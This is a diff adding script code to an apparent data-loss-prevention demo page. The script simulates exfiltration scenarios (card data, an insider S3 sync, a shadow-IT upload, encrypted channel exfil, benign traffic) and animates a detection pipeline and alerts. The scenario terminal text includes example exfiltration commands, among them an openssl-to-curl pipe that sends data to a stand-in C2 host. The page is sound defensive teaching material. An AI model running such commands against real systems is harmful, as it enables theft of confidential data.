+    alertDetail: '1,800 Luhn-valid PANs detected in outbound POST. CVV and track-2 data present. Destination IP blacklisted. Token substitution enforced.',
+    tags: ['PCI-DSS','card-data','PAN','CVV','malware'],
+    action: 'Outbound POST blocked · Destination IP added to blocklist · Tokenization applied · PCI forensic log preserved · Alert to compliance team'
+  },
+  insider: {
+    name: 'Insider Threat',
+    info: '<strong>Scenario 3 — Malicious Insider</strong>A DevOps engineer with legitimate S3 access is copying proprietary source code and internal API keys to a personal Dropbox account before resignation. Low-and-slow exfiltration pattern designed to evade threshold-based detection.',
+    terminal: [
+      'dev@prod-server:~$ aws s3 sync s3://prod-codebase .',
+      '  --quiet --no-progress',
+      '# Uploading to personal dropbox...',
+      '# Files: 2,847 | Size: 680 MB'
+    ],
+    payload: '"file":"<span style=color:var(--amber)>core/auth/jwt_secret.key</span>",<br>"content":"<span style=color:var(--amber)>sk_prod_9xK2mN...REDACTED</span>",<br>"repo":"acme-core-engine","branch":"main",<br>"sensitivity":"<span style=color:var(--red)>CONFIDENTIAL</span>"',
+    ueba: { time:'6:45 PM (OK)', vol:'680 MB ⚠', geo:'Same city', priv:'Elevated ⚠', bars:[20,65,10,90] },
+    scores: [75,80,85,95,92],
+    verdict: 'block',
+    regulation: 'IP / Data governance',
+    alertTitle: 'Insider IP Exfiltration Detected',
+    alertSev: 'sev-high',
+    alertDetail: 'Bulk S3 sync to personal cloud app. Secret key files (.key, .pem) detected. Dest: personal Dropbox (shadow IT). UEBA: privilege deviation, volume spike.',
+    tags: ['insider','shadow-IT','IP-theft','S3','secret-key'],
+    action: 'Transfer blocked · Employee flagged for HR review · S3 bucket ACLs locked · Secret rotation triggered automatically · DLP forensic copy retained'
+  },
+  shadow: {
+    name: 'Shadow IT Upload',
+    info: '<strong>Scenario 4 — Shadow IT / Unsanctioned SaaS</strong>An employee uploads a confidential quarterly financial report to personal Google Drive for "convenience". The file contains M&A details and unreleased earnings data — a major compliance and insider trading risk.',
+    terminal: [
+      'employee@workstation:~$ # Uploading via browser',
+      '# File: Q3-2024-MA-Targets-CONFIDENTIAL.xlsx',
+      '# Destination: drive.google.com (personal)',
+      '# File size: 4.2 MB | Contains: earnings data'
+    ],
+    payload: '"file":"<span style=color:var(--amber)>Q3-MA-Targets-CONFIDENTIAL.xlsx</span>",<br>"contains":"Unreleased earnings, M&A targets",<br>"dest":"personal-gdrive@gmail.com",<br>"classification":"<span style=color:var(--red)>CONFIDENTIAL — DO NOT SHARE</span>"',
+    ueba: { time:'2:10 PM (OK)', vol:'4.2 MB (OK)', geo:'Office IP', priv:'Normal', bars:[5,10,5,8] },
+    scores: [82,78,70,99,35],
+    verdict: 'alert',
+    regulation: 'GDPR Art.32 / DPDPA',
+    alertTitle: 'Shadow IT Upload — Unsanctioned App',
+    alertSev: 'sev-high',
+    alertDetail: 'CASB detected upload to personal Google Drive. File classified CONFIDENTIAL. Destination: unsanctioned personal SaaS. User notified. Transfer logged.',
+    tags: ['shadow-IT','CASB','SaaS','confidential','GDPR'],
+    action: 'Upload blocked by CASB · User warned with policy pop-up · IT notified · File classification metadata logged · Compliance ticket opened'
+  },
+  encrypted: {
+    name: 'Encrypted Exfil',
+    info: '<strong>Scenario 5 — Encrypted Channel Exfiltration (Research Gap)</strong>An APT actor exfiltrates data using TLS 1.3 with ephemeral keys, bypassing traditional network DLP. This demonstrates the key research gap identified in the paper — encrypted traffic blindness. CASB proxy must actively terminate TLS to inspect.',
+    terminal: [
+      'apt@host:~$ openssl enc -aes-256-gcm \\',
+      '  -in sensitive_data.tar.gz \\',
+      '  | curl -k --http2 https://c2.nation-state.net/',
+      '# TLS 1.3 + ephemeral ECDH — passive DLP blind'
+    ],
+    payload: '"channel":"TLS 1.3 + ECDHE","cipher":"AES-256-GCM",<br>"key_exchange":"X25519 ephemeral",<br>"dlp_bypass":"<span style=color:var(--amber)>network-DLP blind spot</span>",<br>"mitigation":"<span style=color:var(--green)>CASB proxy TLS termination</span>"',
+    ueba: { time:'3:30 PM (OK)', vol:'900 MB ⚠', geo:'Nation-state IP ⚠', priv:'Root ⚠', bars:[15,80,95,95] },
+    scores: [40,55,30,95,95],
+    verdict: 'alert',
+    regulation: 'Open research gap',
+    alertTitle: 'Encrypted Exfiltration — Partial Block',
+    alertSev: 'sev-high',
+    alertDetail: 'TLS 1.3 traffic to nation-state IP. Network DLP blind — CASB proxy TLS termination engaged. Content partially inspected. Volume + geo anomaly flagged.',
+    tags: ['TLS1.3','APT','research-gap','CASB-proxy','nation-state'],
+    action: 'CASB proxy TLS termination applied · Connection throttled · IP reputation check triggered · Threat intel team alerted · Encrypted traffic research gap noted'
+  },
+  benign: {
+    name: 'Benign Traffic',
+    info: '<strong>Scenario 6 — Benign Normal Traffic</strong>Standard business email with a non-sensitive weekly team update. No PII, no credentials, no sensitive data. DLP engine should pass this cleanly to demonstrate low false-positive performance.',
+    terminal: [
+      'user@laptop:~$ # Sending weekly team update',
+      '# To: team@company.com',
+      '# Subject: Standup notes - Thursday',
+      '# No sensitive content detected'
+    ],
+    payload: '"to":"team@company.com","subject":"Standup notes",<br>"body":"Hi all, reminder all-hands Thursday 3PM Room B.<br>Please review agenda. Q3 updates prepared.",<br>"classification":"<span style=color:var(--green)>PUBLIC / ROUTINE</span>"',
+    ueba: { time:'10:15 AM (OK)', vol:'12 KB (OK)', geo:'Office IP', priv:'Normal', bars:[5,2,2,3] },
+    scores: [2,5,3,8,5],
+    verdict: 'allow',
+    regulation: 'N/A',
+    alertTitle: 'Traffic Cleared — No Threat',
+    alertSev: 'sev-low',
+    alertDetail: 'Outbound email. No PII/PHI/PCI patterns detected. UEBA normal. Destination sanctioned. Classification: routine.',
+    tags: ['cleared','no-threat','normal'],
+    action: 'Traffic allowed · No action required · Event logged for audit trail'
+  }
+};
+
+// ─── LOAD SCENARIO ──────────────────────────────────────────────────
+function loadScenario(key) {
+  currentScenario = key;
+  document.querySelectorAll('.scenario-btn').forEach(b => b.classList.remove('active'));
+  document.getElementById('btn-'+key).classList.add('active');
+  const s = scenarios[key];
+  document.getElementById('scenario-info').innerHTML = s.info;
+  document.getElementById('payload-preview').innerHTML = s.payload;
+  const u = s.ueba;
+  document.getElementById('ueba-time').innerHTML = u.time;
+  document.getElementById('ueba-vol').innerHTML = u.vol;
+  document.getElementById('ueba-geo').innerHTML = u.geo;
+  document.getElementById('ueba-priv').innerHTML = u.priv;
+  ['time','vol','geo','priv'].forEach((k,i) => {
+    const bar = document.getElementById('bar-'+k);
+    bar.style.width = u.bars[i] + '%';
+    bar.style.background = u.bars[i] > 70 ? 'var(--red)' : u.bars[i] > 40 ? 'var(--amber)' : 'var(--green)';
+  });
+  document.getElementById('ueba-time').style.color = u.bars[0]>70?'var(--red)':u.bars[0]>40?'var(--amber)':'var(--green)';
+  document.getElementById('ueba-vol').style.color = u.bars[1]>70?'var(--red)':u.bars[1]>40?'var(--amber)':'var(--green)';
+  document.getElementById('ueba-geo').style.color = u.bars[2]>70?'var(--red)':u.bars[2]>40?'var(--amber)':'var(--green)';
+  document.getElementById('ueba-priv').style.color = u.bars[3]>70?'var(--red)':u.bars[3]>40?'var(--amber)':'var(--green)';
+
+  // reset terminal
+  document.getElementById('terminal').innerHTML = s.terminal.map((l,i) =>
+    `<span class="term-line"><span class="term-prompt">${i===0?'$ ':' '}</span><span class="term-cmd">${l}</span></span>`
+  ).join('') + '<span class="term-cursor"></span>';
+
+  resetPipeline();
+}
+
+// ─── RESET ─────────────────────────────────────────────────────────
+function resetPipeline() {
+  ['regex','nlp','finger','casb','ueba','crypto'].forEach(id => {
+    const el = document.getElementById('step-'+id);
+    el.className = 'pipeline-step';
+    document.getElementById('status-'+id).textContent = 'idle';
+    document.getElementById('fill-'+id).style.width = '0%';
+  });
+  document.getElementById('verdict-box').className = 'verdict-box verdict-idle';
+  document.getElementById('verdict-label').textContent = 'AWAITING';
+  document.getElementById('verdict-sub').textContent = 'No event in progress';
+  document.getElementById('score-display').textContent = '—';
+  document.getElementById('score-display').style.color = 'var(--muted)';
+  document.getElementById('score-ring-circle').style.strokeDashoffset = '201';
+  document.getElementById('score-ring-circle').style.stroke = '#00d4ff';
+  document.getElementById('engine-badge').textContent = 'STANDBY';
+  document.getElementById('attack-badge').textContent = 'READY';
+  document.getElementById('crypto-info').style.display = 'none';
+  running = false;
+  document.getElementById('attack-btn').disabled = false;
+}
+
+function resetDemo() {
+  stats = { attempts:0, blocked:0, leaked:0, alerts:0, critical:0, mitigated:0 };
+  updateStats();
+  resetPipeline();
+  document.getElementById('soc-body').innerHTML = '<div style="color:var(--dim);font-size:11px;text-align:center;padding:30px 0">No alerts yet.<br>Launch an attack to see detections.</div>';
+  document.getElementById('packet-canvas').innerHTML = '';
+  logLines = [];
+  document.getElementById('log-ticker').textContent = 'Demo reset. Ready to run new scenario... DLP engine armed...';
+  loadScenario(currentScenario);
+}
+
+// ─── LAUNCH ATTACK ──────────────────────────────────────────────────
+async function launchAttack() {
+  if (running) return;
+  running = true;
+  document.getElementById('attack-btn').disabled = true;
+  stats.attempts++;
+  updateStats();
+
+  const s = scenarios[currentScenario];
+  document.getElementById('attack-badge').textContent = 'ATTACKING';
+  document.getElementById('engine-badge').textContent = 'SCANNING';
+  addLog(`[EVENT] New data movement event detected | scenario:${s.name}`);
+
+  // Animate packets
+  animatePackets(s.verdict === 'allow');
+
+  const steps = ['regex','nlp','finger','casb','ueba','crypto'];
+  const stepNames = ['Regex pattern match','TF-IDF/NLP classify','Document fingerprint','CASB policy check','UEBA anomaly score','Crypto/KMS verify'];
+  const scores = s.scores;
+
+  let runningScore = 0;
+
+  for (let i = 0; i < steps.length; i++) {
+    const id = steps[i];
+    const el = document.getElementById('step-'+id);
+    const statusEl = document.getElementById('status-'+id);
+    const fillEl = document.getElementById('fill-'+id);
+
+    el.className = 'pipeline-step scanning';
+    statusEl.textContent = 'scanning...';
+    addLog(`[DLP] Layer ${i+1}: ${stepNames[i]} — analyzing...`);
+    await sleep(400 + Math.random()*300);
+
+    const sc = scores[i];
+    fillEl.style.width = sc + '%';
+    runningScore = Math.round(scores.slice(0,i+1).reduce((a,b)=>a+b,0)/(i+1));
+    updateScoreRing(runningScore, s.verdict);
+
+    if (sc > 70) {
+      el.className = 'pipeline-step ' + (sc > 85 ? 'blocked' : 'flagged');
+      statusEl.textContent = `${sc}% — ${sc>85?'HIGH RISK':'SUSPICIOUS'}`;
+      addLog(`[DLP] Layer ${i+1}: TRIGGERED — score ${sc}% | rule:${stepNames[i]}`);
+    } else {
+      el.className = 'pipeline-step clear';
+      statusEl.textContent = `${sc}% — clear`;
+      addLog(`[DLP] Layer ${i+1}: clear — score ${sc}%`);
+    }
+    await sleep(150);
+  }
+
+  await sleep(300);
+
+  const finalScore = Math.round(scores.reduce((a,b)=>a+b,0)/scores.length);
+  updateScoreRing(finalScore, s.verdict);
+  document.getElementById('score-display').textContent = finalScore;
+
+  // Show crypto info for block scenarios
+  if (s.verdict === 'block' || s.verdict === 'alert') {
+    document.getElementById('crypto-info').style.display = 'block';
+  }
+
+  // Verdict
+  if (s.verdict === 'block') {
+    stats.blocked++;
+    stats.alerts++;
+    stats.critical++;
+    setVerdict('block', '✗ BLOCKED', `Exfiltration prevented · ${s.regulation} · Score: ${finalScore}/100`);
+    addLog(`[VERDICT] BLOCK — exfiltration prevented | score:${finalScore} | regulation:${s.regulation}`);
+    document.getElementById('attack-badge').textContent = 'BLOCKED';
+    showFlash('BLOCKED', '🛡 Data Exfiltration Prevented', `The DLP engine detected ${s.name} attempt. Composite risk score: ${finalScore}/100. The data transmission was blocked before leaving the cloud perimeter. Regulation: ${s.regulation}.`);
+  } else if (s.verdict === 'alert') {
+    stats.alerts++;
+    stats.leaked++;
+    setVerdict('alert', '⚑ ALERT', `Suspicious traffic · Analyst review required · Score: ${finalScore}/100`);
+    addLog(`[VERDICT] ALERT — suspicious event flagged | score:${finalScore}`);
+    document.getElementById('attack-badge').textContent = 'ALERTED';
+  } else {
+    stats.leaked++;
+    stats.mitigated++;
+    setVerdict('allow', '✓ ALLOWED', `No sensitive content detected · Score: ${finalScore}/100`);
+    addLog(`[VERDICT] ALLOW — clean traffic, no action needed | score:${finalScore}`);
+    document.getElementById('attack-badge').textContent = 'PASSED';
+  }
+
+  document.getElementById('engine-badge').textContent = s.verdict.toUpperCase();
+  updateStats();
+  addSOCAlert(s);
+  await sleep(400);
+  running = false;
+}
+
+// ─── HELPERS ────────────────────────────────────────────────────────
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+function updateScoreRing(score, verdict) {
+  const circle = document.getElementById('score-ring-circle');
+  const offset = 201 - (201 * score / 100);
+  circle.style.strokeDashoffset = offset;
+  circle.style.stroke = score > 65 ? 'var(--red)' : score > 35 ? 'var(--amber)' : 'var(--green)';
+  const display = document.getElementById('score-display');
+  display.textContent = score;
+  display.style.color = score > 65 ? 'var(--red)' : score > 35 ? 'var(--amber)' : 'var(--green)';
+}
+
+function setVerdict(type, label, sub) {
+  const box = document.getElementById('verdict-box');
+  box.className = 'verdict-box verdict-' + type;
+  const colors = { block: 'var(--red)', alert: 'var(--amber)', allow: 'var(--green)' };
+  document.getElementById('verdict-label').textContent = label;
+  document.getElementById('verdict-label').style.color = colors[type];
+  document.getElementById('verdict-sub').textContent = sub;
+}
+
+function animatePackets(clean) {
+  const canvas = document.getElementById('packet-canvas');
+  canvas.innerHTML = '';
+  const count = clean ? 8 : 12;
+  for (let i = 0; i < count; i++) {
+    setTimeout(() => {
+      const p = document.createElement('div');
+      p.className = 'packet ' + (clean ? 'packet-normal' : (i > 4 ? 'packet-blocked' : 'packet-danger'));
+      p.style.top = (20 + Math.random() * 20) + 'px';
+      p.style.animationDuration = (1.2 + Math.random()) + 's';
+      p.style.animationDelay = (Math.random() * 0.3) + 's';
+      canvas.appendChild(p);
+      setTimeout(() => p.remove(), 3000);
+    }, i * 180);
+  }
+}
+
+function addSOCAlert(s) {
+  const body = document.getElementById('soc-body');
+  if (body.querySelector('div[style]')) body.innerHTML = '';
+
+  const now = new Date().toLocaleTimeString('en-GB',{hour12:false});
+  const entry = document.createElement('div');
+  entry.className = `alert-entry ${s.alertSev}`;
+  entry.innerHTML = `
+    <div class="alert-top">
+      <span class="alert-type" style="color:${s.alertSev==='sev-critical'?'var(--red)':s.alertSev==='sev-high'?'var(--amber)':s.alertSev==='sev-medium'?'var(--accent)':'var(--green)'}">${s.alertTitle}</span>
+      <span class="alert-time">${now}</span>
+    </div>
+    <div class="alert-detail">${s.alertDetail}</div>
+    <div class="alert-tags">${s.tags.map(t=>`<span class="tag">${t}</span>`).join('')}</div>
+    <div style="margin-top:8px;padding-top:8px;border-top:1px solid rgba(255,255,255,0.06);font-size:10px;color:var(--accent)">⚡ ${s.action}</div>
+  `;
+  body.insertBefore(entry, body.firstChild);
+}
+
+function addLog(msg) {
+  const now = new Date().toLocaleTimeString('en-GB',{hour12:false});
+  logLines.push(`${now} ${msg}`);
+  if (logLines.length > 40) logLines.shift();
+  const ticker = document.getElementById('log-ticker');
+  ticker.textContent = logLines.slice(-12).join(' · ') + '  ';
+  const dur = ticker.textContent.length * 0.12;
+  ticker.style.animation = `ticker-scroll ${dur}s linear infinite`;
+}
+
+function updateStats() {
+  document.getElementById('stat-attempts').textContent = stats.attempts;
+  document.getElementById('stat-blocked').textContent = stats.blocked;
+  document.getElementById('stat-leaked').textContent = stats.leaked;
+  document.getElementById('stat-alerts').textContent = stats.alerts;
+  document.getElementById('stat-critical').textContent = stats.critical;
+  document.getElementById('stat-mitigated').textContent = stats.mitigated;
+}
+
+function showFlash(stamp, title, sub) {
+  document.getElementById('flash-stamp').textContent = stamp;
+  document.getElementById('flash-stamp').style.opacity = '1';
+  document.getElementById('flash-title').textContent = title;
+  document.getElementById('flash-sub').textContent = sub;
+  document.getElementById('flash-overlay').className = 'flash-overlay show';
+}
+
+function closeFlash() {
+  document.getElementById('flash-overlay').className = 'flash-overlay';
+}
+
+// Init
+loadScenario('phi');
+addLog('[SYSTEM] CloudShield DLP engine v3.2 started');
+addLog('[SYSTEM] CASB proxy armed on port 443/8443');
+addLog('[SYSTEM] UEBA baselines loaded (8,400 user profiles)');
+addLog('[SYSTEM] Zero Trust policy engine online');
+addLog('[SYSTEM] Ready — select a scenario and launch attack');
+</script>
+</body>
+</html>
